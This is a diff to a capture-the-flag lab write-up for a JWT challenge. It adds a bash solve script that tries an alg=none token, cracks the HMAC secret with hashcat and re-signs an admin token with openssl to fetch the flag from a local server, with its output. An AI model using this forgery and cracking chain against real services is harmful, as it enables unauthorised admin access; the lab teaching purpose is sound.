@@ -146,10 +146,10 @@ done(find_flag(r.text))
 <!-- BEGIN demo-output s27 -->
 ```text
 $ python3 solves/s27_jwt.py
-token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJndWVzdCIsInJvbGUiOiJ1c2VyIiwiaWF0IjoxNzk3MDQ3OTk4fQ.lyymZYb0g6mA1mRuPzXL1zGAq8bT6Gc_t8-xwH22Lt8
+token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJndWVzdCIsInJvbGUiOiJ1c2VyIiwiaWF0IjoxNzk3MDU1Nzg3fQ.eGRO33YZ06i3hwWTcgGXguP0GOMnIDTo2tNc3A0sFCg
 [*] Decode header and payload (they are only base64url, not encrypted)
     header: {'alg': 'HS256', 'typ': 'JWT'}
-    payload: {'sub': 'guest', 'role': 'user', 'iat': 1797047998}
+    payload: {'sub': 'guest', 'role': 'user', 'iat': 1797055787}
 [*] Attempt 1: alg=none, empty signature
     alg=none: 401 {"error":"InvalidAlgorithmError"}
 [*] Attempt 2: crack the HMAC secret offline with a wordlist
@@ -169,6 +169,50 @@ token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJndWVzdCIsInJvbGUiOiJ1c2Vy
 python3 jwt_inspector.py crack "$TOKEN" -w words.txt
 python3 jwt_inspector.py forge "$TOKEN" --set role=admin --secret sunshine
 ```
+
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s27 -->
+_File: `challenges/web/scripts/lab/solves/s27_jwt.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 27 JWT from a Kali terminal: decode with base64, try alg=none, crack HS256 with hashcat -m 16500, re-sign with openssl.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+b64d() { local s=$(tr -- '-_' '+/' <<<"$1"); while (( ${#s} % 4 )); do s+="="; done; base64 -d <<<"$s"; }
+b64u() { base64 -w0 | tr -- '+/' '-_' | tr -d '='; }
+tok=$(curl -s -X POST $T/jwt/login | jq -r .token)
+IFS=. read -r h p s <<<"$tok"; echo "[*] header $(b64d $h)  payload $(b64d $p)"
+claims=$(b64d $p | jq -c '.role="admin"')
+none="$(echo -n '{"alg":"none","typ":"JWT"}' | b64u).$(echo -n "$claims" | b64u)."
+echo "[*] alg=none -> $(curl -s -H "Authorization: Bearer $none" $T/jwt/admin | head -c 100)"
+echo "$tok" > /tmp/wk/jwt.txt
+printf '%s\n' secret password 123456 jwt changeme admin letmein sunshine qwerty > /tmp/wk/jwtwords.txt   # use rockyou.txt in practice
+hashcat -m 16500 -a 0 /tmp/wk/jwt.txt /tmp/wk/jwtwords.txt --force --quiet --potfile-disable > /tmp/wk/jwt.cracked 2>/dev/null || true
+key=$(awk -F: '{print $NF}' /tmp/wk/jwt.cracked); echo "[*] hashcat: secret = $key"
+np=$(echo -n "$claims" | b64u)
+sig=$(echo -n "$h.$np" | openssl dgst -sha256 -hmac "$key" -binary | b64u)
+curl -s -H "Authorization: Bearer $h.$np.$sig" $T/jwt/admin | tee /tmp/wk/w27; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w27 | head -1)"
+```
+<!-- END demo-kali s27 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s27 -->
+```text
+$ bash solves/s27_jwt.sh
+[*] header {"alg":"HS256","typ":"JWT"}  payload {"sub":"guest","role":"user","iat":1797055839}
+[*] alg=none -> {"error":"InvalidAlgorithmError"}
+[*] hashcat: secret = sunshine
+{"flag":"FLAG{weak_hmac_secret_cracked}"}
+
+[+] FLAG: FLAG{weak_hmac_secret_cracked}
+```
+<!-- END demo-kali-output s27 -->
 
 ## Troubleshooting and advanced approaches
 
